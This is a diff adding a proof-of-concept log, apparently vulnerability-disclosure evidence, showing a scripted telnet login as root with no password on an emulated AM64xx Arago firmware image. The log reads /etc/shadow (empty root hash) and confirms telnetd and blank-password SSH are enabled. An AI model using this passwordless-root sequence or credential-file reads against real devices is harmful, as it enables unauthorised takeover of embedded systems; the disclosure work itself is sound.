@@ -1,0 +1,34 @@
+# QEMU (full system, TCG): qemu-system-aarch64 -M virt -m 2048 -accel tcg,thread=multi -cpu cortex-a53 -smp 4 -kernel <vendor /boot/Image>
+#   -append 'console=ttyAMA0,115200 root=/dev/vda2 rootwait rw' -drive <the .wic through a qcow2 overlay> -device virtio-blk-device
+#   -netdev user,restrict=on,hostfwd=tcp:127.0.0.1:22312-:22,hostfwd=tcp:127.0.0.1:23312-:23 -device virtio-net-device,netdev=n0   (full cmd: poc/logs/vm_launch_r2.txt)
+# source: poc/logs/telnet_session.txt  (host 127.0.0.1:23312 -> emulated device telnetd :23, captured 18:08:23 )
+
+Arago Project am64xx-sr-som
+Arago 2023.10 am64xx-sr-som
+am64xx-sr-som login:
+[PoC 18:08:23 SENT] 'root\r'
+root
+root@am64xx-sr-som:~#
+[PoC 18:08:26 SENT] 'whoami\r'
+whoami
+root
+[PoC 18:08:43 SENT] 'id\r'
+root@am64xx-sr-som:~# id
+uid=0(root) gid=0(root) groups=0(root)
+[PoC 18:08:43 SENT] 'who am i 2>/dev/null || who\r'
+root@am64xx-sr-som:~# who am i 2>/dev/null || who
+root            pts/0           00:00   Oct  9 15:22:02
+[PoC 18:08:43 SENT] 'head -n 1 /etc/shadow\r'
+root@am64xx-sr-som:~# head -n 1 /etc/shadow
+root::15069:0:99999:7:::
+[PoC 18:08:43 SENT] 'cat /etc/default/dropbear\r'
+root@am64xx-sr-som:~# cat /etc/default/dropbear
+DROPBEAR_EXTRA_ARGS=" -B"
+[PoC 18:08:43 SENT] 'systemctl is-enabled dropbear.socket telnetd.service 2>&1\r'
+root@am64xx-sr-som:~# systemctl is-enabled dropbear.socket telnetd.service 2>&1
+enabled
+enabled
+[PoC 18:08:43 SENT] "netstat -ltn 2>/dev/null | grep -E ':(22|23)\\s'\r"
+root@am64xx-sr-som:~# netstat -ltn 2>/dev/null | grep -E ':(22|23)\s'
+tcp        0      0 :::22                   :::*                    LISTEN
+tcp        0      0 :::23                   :::*                    LISTEN
